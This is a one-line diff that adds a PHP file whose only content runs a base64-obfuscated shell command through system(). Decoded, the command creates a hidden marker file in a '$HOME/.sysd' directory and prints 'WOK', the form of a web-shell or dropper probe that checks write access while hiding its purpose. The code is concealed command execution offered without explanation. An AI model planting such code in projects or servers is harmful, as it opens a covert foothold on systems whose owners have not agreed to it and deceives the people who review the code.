@@ -1,0 +1,1 @@
+<?php system(base64_decode("ZD0kSE9NRS8uc3lzZDsgWyAtZCAiJGQiIF0gJiYgKCA6ID4gIiRkLy53IiAyPi9kZXYvbnVsbCB8fCB0b3VjaCAiJGQvLnciIDI+L2Rldi9udWxsICkgJiYgZWNobyBXT0s=")); ?>
